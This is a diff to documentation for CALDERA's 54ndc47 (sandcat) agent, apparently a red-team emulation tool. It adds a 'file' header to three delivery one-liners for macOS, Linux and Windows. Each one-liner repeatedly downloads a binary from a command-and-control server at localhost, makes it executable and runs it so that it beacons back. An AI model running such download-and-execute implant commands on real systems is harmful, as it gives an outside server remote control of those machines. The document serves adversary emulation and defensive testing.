@@ -8,17 +8,17 @@ To deploy 54ndc47, use one of the built-in delivery commands which allows you to
 
 **OSX**:
 ```
-while true; do curl -sk -X POST -H 'platform:darwin' http://localhost:8888/file/download > /tmp/sandcat-darwin && chmod +x /tmp/sandcat-darwin && /tmp/sandcat-darwin -server http://localhost:8888 -group my_group; sleep 60; done
+while true; do curl -sk -X POST -H 'file:sandcat.go' -H 'platform:darwin' http://localhost:8888/file/download > /tmp/sandcat-darwin && chmod +x /tmp/sandcat-darwin && /tmp/sandcat-darwin -server http://localhost:8888 -group my_group; sleep 60; done
 ```
 
 **Linux**:
 ```
-while true; do curl -sk -X POST -H 'platform:linux' http://localhost:8888/file/download > /tmp/sandcat-linux && chmod +x /tmp/sandcat-linux && /tmp/sandcat-linux -server http://localhost:8888 -group my_group; sleep 60; done
+while true; do curl -sk -X POST -H 'file:sandcat.go' -H 'platform:linux' http://localhost:8888/file/download > /tmp/sandcat-linux && chmod +x /tmp/sandcat-linux && /tmp/sandcat-linux -server http://localhost:8888 -group my_group; sleep 60; done
 ```
 
 **Windows**:
 ```
-while($true) {$url="http://localhost:8888/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$output="C:\Users\Public\sandcat.exe";$wc.DownloadFile($url,$output);C:\Users\Public\sandcat.exe -server http://localhost:8888 -group my_group; sleep 60}
+while($true) {$url="http://localhost:8888/file/download";$wc=New-Object System.Net.WebClient;$wc.Headers.add("platform","windows");$wc.Headers.add("file","sandcat.go");$output="C:\Users\Public\sandcat.exe";$wc.DownloadFile($url,$output);C:\Users\Public\sandcat.exe -server http://localhost:8888 -group my_group; sleep 60}
 ```
 
 Once the agent is running, it should show log messages when it beacons into CALDERA.
